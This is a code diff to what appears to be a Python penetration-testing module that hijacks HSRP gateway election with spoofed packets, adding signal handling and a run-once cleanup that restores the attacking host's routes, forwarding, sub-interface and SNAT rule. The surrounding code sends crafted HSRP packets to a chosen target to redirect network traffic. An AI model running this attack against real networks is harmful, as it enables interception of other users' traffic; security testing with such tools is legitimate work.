@@ -16,6 +16,13 @@ import protocol_parser
 import ipaddress
 from protocols.hsrp_packet import HSRP_PACKET
 
+# The HSRP attack rewrites the host's default route, enables forwarding, adds a
+# sub-interface and an SNAT rule. If the process is interrupted before cleanup,
+# the host is left with broken networking. These flags make clean_up() run
+# exactly once whether the attack finishes, raises, or is signalled.
+_env_prepared = False
+_cleaned = False
+
 
 def detect_if_vulnerable(packet):
     if (packet.haslayer('HSRP')):
@@ -194,15 +201,20 @@ def send_hsrp_packet(hsrp_packet,count):
     else:
         interval = hsrp_packet.hello_interval
 
-    # look into why it won't immediately stop.
-    if (count == 1):
-        sendp(payload_packet, iface=user_var.interface, loop=1, verbose=0, inter=interval)
-    else:
-        sendp(payload_packet, iface=user_var.interface, count=count, verbose=0, inter=interval)
-    
-    clean_up()
+    # Always restore the host, whether the send finishes, raises, or is
+    # signalled (SIGTERM/SIGINT) part-way through.
+    try:
+        if (count == 1):
+            sendp(payload_packet, iface=user_var.interface, loop=1, verbose=0, inter=interval)
+        else:
+            sendp(payload_packet, iface=user_var.interface, count=count, verbose=0, inter=interval)
+    finally:
+        clean_up()
 
 def prepare_environment(hsrp_packet):
+    global _env_prepared, _cleaned
+    _env_prepared = True
+    _cleaned = False
 
     netmask = utility.get_interface_netmask(user_var.interface)
     
@@ -235,6 +247,13 @@ def prepare_environment(hsrp_packet):
 
 
 def clean_up():
+    # Run once, and only if we actually changed anything, so the signal handler
+    # and the send's finally block don't double-undo (or undo a no-op).
+    global _cleaned
+    if _cleaned or not _env_prepared:
+        return
+    _cleaned = True
+
     # FIXME look into cleaning up the other interface
     # FIXME look into this one
     subprocess.Popen(['sudo ip -s -s neigh flush all'], stdout=subprocess.PIPE, shell=True)
@@ -256,8 +275,8 @@ def clean_up():
     print('Cleaning up environment - Removing created interface')
     subprocess.Popen(['ifconfig {}:99 down'.format(user_var.interface)], stdout=subprocess.PIPE, shell=True)
 
-def keyboard_interrupt_handler(signal, frame):
-    print("Interrupt recieved. Cleaning up...".format(signal))
+def signal_cleanup_handler(signum, frame):
+    print("Signal {} received. Cleaning up before exit...".format(signum))
     clean_up()
     exit(0)
 
@@ -269,8 +288,12 @@ def hsrp_attack_start(count):
     if '1' in enable_ipv4_forwarding:
         hsrp_config.set_ipv4_forward_enabled(True)
 
-    signal.signal(signal.SIGINT, keyboard_interrupt_handler)
-    
+    # Catch Ctrl-C (SIGINT), `timeout`/`kill` (SIGTERM) and hang-ups (SIGHUP)
+    # so the host is restored however the attack is stopped.
+    signal.signal(signal.SIGINT, signal_cleanup_handler)
+    signal.signal(signal.SIGTERM, signal_cleanup_handler)
+    signal.signal(signal.SIGHUP, signal_cleanup_handler)
+
     for v_packet in vulnerable_hsrp_packets:
         if (v_packet.source_ip == user_var.target):
             send_hsrp_packet(v_packet,count)
